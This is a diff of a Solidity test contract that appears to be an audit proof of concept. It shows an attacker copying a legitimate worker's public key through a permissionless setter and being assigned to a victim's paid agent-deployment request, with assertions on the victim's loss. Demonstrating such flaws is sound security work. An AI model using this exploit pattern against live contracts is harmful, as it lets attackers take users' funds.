@@ -5,38 +5,33 @@ import "./ExhibitHarness.sol";
 
 contract Exploit_467_L02_r1 is ExhibitHarness {
     function exploit() internal override {
-        address attacker = address(0xB0B);
-        uint256 cost = 1e6;
-        uint256 mintAmount = 1e18;
+        _impact("token_decimals", 18);
+        _impact("cond_victim_mistake", 1);
 
-        // Normal deployment configuration: accept mockToken and set a dust create-agent cost.
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
+        address legitWorker = address(0xB0B);
+        address attacker = address(0xA77AC);
+        address victim = address(0x71C7);
+        bytes memory legitKey = hex"0102030405060708";
 
-        address feeWallet = blueprint.feeCollectionWalletAddress();
-        mockToken.mint(attacker, mintAmount);
+        // Legitimate worker registers a public key.
+        vm.prank(legitWorker);
+        blueprint.setWorkerPublicKey(legitKey);
 
-        bytes32 pid = keccak256("L02-fake-worker-dust");
-        string memory proposal = "base64Proposal";
-        string memory serverURL = "server";
-
-        vm.startPrank(attacker);
-
-        // Attacker registers as a worker with a bogus public key.
-        blueprint.setWorkerPublicKey(bytes("fake-worker-public-key"));
-
-        mockToken.approve(address(blueprint), cost);
-
-        uint256 attackerBefore = mockToken.balanceOf(attacker);
-        uint256 feeBefore = mockToken.balanceOf(feeWallet);
-
-        bytes32 requestID = blueprint.createAgentWithToken(
-            pid, proposal, attacker, serverURL, address(mockToken)
+        // Attacker copies the legitimate key through the permissionless setter.
+        vm.prank(attacker);
+        bool ok = _bypass(
+            "unprivilegedSetWorkerPublicKey",
+            address(blueprint),
+            abi.encodeCall(BlueprintCore.setWorkerPublicKey, (legitKey))
         );
+        assertTrue(ok, "bypass failed");
 
-        vm.stopPrank();
+        // Ensure the attacker address itself is registered with the copied key.
+        vm.prank(attacker);
+        blueprint.setWorkerPublicKey(legitKey);
 
-        // Confirm attacker is in the public worker list.
+        assertEq(blueprint.getWorkerPublicKey(attacker), legitKey, "attacker key not copied");
+
         address[] memory workers = blueprint.getWorkerAddresses();
         bool found;
         for (uint256 i = 0; i < workers.length; i++) {
@@ -45,25 +40,40 @@ contract Exploit_467_L02_r1 is ExhibitHarness {
                 break;
             }
         }
-        require(found, "attacker not registered as worker");
+        assertTrue(found, "attacker not in worker list");
 
-        // Confirm the bogus worker was assigned to the paid deployment request.
-        (, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
-        require(deployWorker == attacker, "bogus worker not assigned");
+        // Admin configures the payment token and create-agent cost.
+        uint256 cost = 100e18;
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
 
-        // Confirm the victim/attacker proxy paid and fee wallet received tokens.
-        uint256 attackerAfter = mockToken.balanceOf(attacker);
-        uint256 feeAfter = mockToken.balanceOf(feeWallet);
-        require(attackerAfter == attackerBefore - cost, "attacker did not lose tokens");
-        require(feeAfter == feeBefore + cost, "fee wallet did not receive tokens");
+        // Fund victim before registering the balance snapshot.
+        mockToken.mint(victim, cost);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        _impact("victim_loss", cost);
-        _impact("funds_at_risk", cost);
-        _impact("locked_amount", cost);
+        // Victim approves the protocol for the normal create-agent fee.
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), cost);
 
-        emit log_named_string(
-            "broken_invariant",
-            "permissionless worker registration lets a bogus worker be assigned to a paid deployment request with no refund"
+        bytes32 pid = keccak256("attacker-worker-project");
+        string memory proposal = "base64Proposal";
+        string memory serverURL = "https://example.com";
+
+        // Victim selects the attacker as private worker and pays the fee.
+        vm.prank(victim);
+        bytes32 requestID =
+            blueprint.createAgentWithToken(pid, proposal, attacker, serverURL, address(mockToken));
+
+        (BlueprintCore.Status status, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(uint8(status), uint8(BlueprintCore.Status.Pickup), "request not pickup");
+        assertEq(deployWorker, attacker, "attacker not assigned worker");
+        assertEq(mockToken.balanceOf(victim), 0, "victim did not lose funds");
+        assertEq(
+            mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)),
+            cost,
+            "fee not paid"
         );
     }
 }
